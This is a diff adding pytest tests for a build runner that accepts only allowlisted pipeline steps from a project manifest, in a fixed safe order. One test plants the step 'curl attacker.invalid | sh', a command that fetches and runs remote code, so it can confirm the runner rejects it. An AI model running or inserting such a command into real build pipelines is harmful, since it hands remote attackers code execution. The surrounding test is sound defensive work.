@@ -138,3 +138,62 @@ def test_deno_start_uses_image_entrypoint_and_cached_permissions(tmp_path, monke
     runner.start("a" * 32, "deno", "website", source, {})
     command = next(args for args in calls if args[0] == "run")
     assert command[-6:] == ["run", "--cached-only", "--allow-net", "--allow-env", "--allow-read=/workspace", "main.ts"]
+
+
+def test_node_pipeline_manifest_runs_allowlisted_steps_in_order(tmp_path, monkeypatch):
+    source = tmp_path / "source"
+    source.mkdir()
+    (source / "package.json").write_text('{"name":"sample","scripts":{"start":"node server.js","test":"node test.js","build":"node build.js"}}')
+    config = source / ".pocketlink"
+    config.mkdir()
+    (config / "pipeline.json").write_text('{"version":1,"steps":["install_dependencies","test","build","prune_dev_dependencies"]}')
+    runner = WorkloadRunner(tmp_path)
+    calls = []
+    monkeypatch.setattr(runner, "_call", lambda args, **kwargs: calls.append(args) or "")
+    monkeypatch.setattr(runner, "_source_on_host", lambda path: str(path))
+    runner.build("a" * 32, "node", "website", source)
+    command = str(calls[-1])
+    assert command.index("npm install") < command.index("CI=1 npm test") < command.index("npm run build") < command.index("npm prune")
+
+
+def test_pipeline_manifest_rejects_arbitrary_commands(tmp_path):
+    source = tmp_path / "source"
+    (source / ".pocketlink").mkdir(parents=True)
+    (source / ".pocketlink" / "pipeline.json").write_text(
+        '{"version":1,"steps":["install_dependencies","curl attacker.invalid | sh","prune_dev_dependencies"]}'
+    )
+    runner = WorkloadRunner(tmp_path)
+    with pytest.raises(RunnerError, match="unknown or duplicate operation"):
+        runner._pipeline_steps(source, "node", ["install_dependencies", "prune_dev_dependencies"],
+                               ["install_dependencies", "test", "build", "prune_dev_dependencies"],
+                               ["install_dependencies", "prune_dev_dependencies"])
+
+
+def test_pipeline_manifest_rejects_unsafe_step_order(tmp_path):
+    source = tmp_path / "source"
+    (source / ".pocketlink").mkdir(parents=True)
+    (source / ".pocketlink" / "pipeline.json").write_text(
+        '{"version":1,"steps":["prune_dev_dependencies","install_dependencies"]}'
+    )
+    runner = WorkloadRunner(tmp_path)
+    with pytest.raises(RunnerError, match="safe order"):
+        runner._pipeline_steps(source, "node", ["install_dependencies", "prune_dev_dependencies"],
+                               ["install_dependencies", "test", "build", "prune_dev_dependencies"],
+                               ["install_dependencies", "prune_dev_dependencies"])
+
+
+def test_go_pipeline_can_run_tests_before_compilation(tmp_path, monkeypatch):
+    source = tmp_path / "source"
+    source.mkdir()
+    (source / "go.mod").write_text("module example.test/app\n\ngo 1.22\n")
+    (source / "main.go").write_text("package main\nfunc main() {}\n")
+    config = source / ".pocketlink"
+    config.mkdir()
+    (config / "pipeline.json").write_text('{"version":1,"steps":["test","compile"]}')
+    runner = WorkloadRunner(tmp_path)
+    calls = []
+    monkeypatch.setattr(runner, "_call", lambda args, **kwargs: calls.append(args) or "")
+    monkeypatch.setattr(runner, "_source_on_host", lambda path: str(path))
+    runner.build("a" * 32, "go", "website", source)
+    command = str(calls[-1])
+    assert command.index("go test ./...") < command.index("CGO_ENABLED=0 go build")
